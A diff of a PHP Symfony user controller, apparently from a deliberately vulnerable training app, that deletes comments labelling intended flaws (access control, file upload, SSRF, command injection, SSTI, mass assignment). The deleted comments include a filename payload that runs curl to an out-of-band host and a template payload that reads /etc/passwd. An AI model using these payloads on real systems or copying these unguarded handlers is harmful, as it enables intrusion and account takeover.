@@ -24,9 +24,6 @@ class UserController extends AbstractController
         ]);
     }
 
-    /**
-     * #VULNERABILITY: Intended vulnerable request (Missing right control)
-     */
     #[Route('/user/password/{user}', name: 'app_user_password', methods: ['POST'])]
     public function changePassword(User $user, Request $request, UserRepository $userRepository): Response
     {
@@ -46,9 +43,6 @@ class UserController extends AbstractController
         return $this->redirectToRoute('app_user');
     }
 
-    /**
-     * #VULNERABILITY: Intended vulnerable request (Missing right control leading to privilege escalation)
-     */
     #[Route('/user/email/{user}', name: 'app_user_email', methods: ['POST'])]
     public function changeEmail(User $user, Request $request, UserRepository $userRepository): Response
     {
@@ -66,9 +60,6 @@ class UserController extends AbstractController
         return $this->redirectToRoute('app_user');
     }
 
-    /**
-     * #VULNERABILITY: Intended vulnerable request (File Upload - No extension check)
-     */
     #[Route('/user/avatar/{user}', name: 'app_user_avatar', methods: ['POST'])]
     public function uploadAvatar(Request $request, UserRepository $userRepository, User $user): Response
     {
@@ -105,9 +96,6 @@ class UserController extends AbstractController
         return $this->redirectToRoute('app_user');
     }
 
-    /**
-     * #VULNERABILITY: Intended vulnerable request (SSRF - Server Side Request Forgery)
-     */
     #[Route('/user/avatar/url/{user}', name: 'app_user_url_avatar', methods: ['POST'])]
     public function getAvatarFromUrl(
         Request $request,
@@ -145,9 +133,6 @@ class UserController extends AbstractController
         return $this->redirectToRoute('app_user');
     }
 
-    /**
-     * #VULNERABILITY: Intended vulnerable request (Missing right control)
-     */
     #[Route('/user/avatar/delete/{user}', name: 'app_user_avatar_delete', methods: ['GET'])]
     public function deleteAvatar(User $user, UserRepository $userRepository): Response
     {
@@ -164,15 +149,6 @@ class UserController extends AbstractController
         $this->addFlash('success', 'Avatar deleted successfully');
         return $this->redirectToRoute('app_user');
     }
-
-    /**
-     *  #VULNERABILITY: Intended vulnerable request (Command injection)
-     *
-     * Content-Disposition: form-data; name="avatar"; filename="echo.php;php -r '$sl=chr(47);$dot=chr(46);echo shell_exec(\"curl 547om5ntdolqiea4gzy8rj8jpav1jr7g${dot}oastify${dot}com\");';#"
-     * Content-Type: application/x-php
-     *
-     * <?php echo "Test"; ?>
-     */
 
     #[Route('/user/avatar/resize/{user}', name: 'app_user_avatar_resize', methods: ['GET'])]
     public function resizeAvatar(User $user): Response
@@ -198,11 +174,6 @@ class UserController extends AbstractController
         return $this->redirectToRoute('app_user');
     }
 
-    /**
-     *  #VULNERABILITY: Intended vulnerable request (SSTI)
-     *
-     * Payload example: {{'/etc/passwd'|file_excerpt(1,30)}}
-     */
     #[Route('/user/about/', name: 'app_user_about', methods: ['POST'])]
     public function about(
         Request $request,
@@ -226,9 +197,6 @@ class UserController extends AbstractController
         return $this->render('user/edit.html.twig', ['user' => $user]);
     }
 
-    /**
-     * #VULNERABILITY: Intended vulnerable request (Mass Assignment)
-     */
     #[Route('/user/edit/', name: 'app_user_edit', methods: ['POST'])]
     public function edit(
         Request $request,
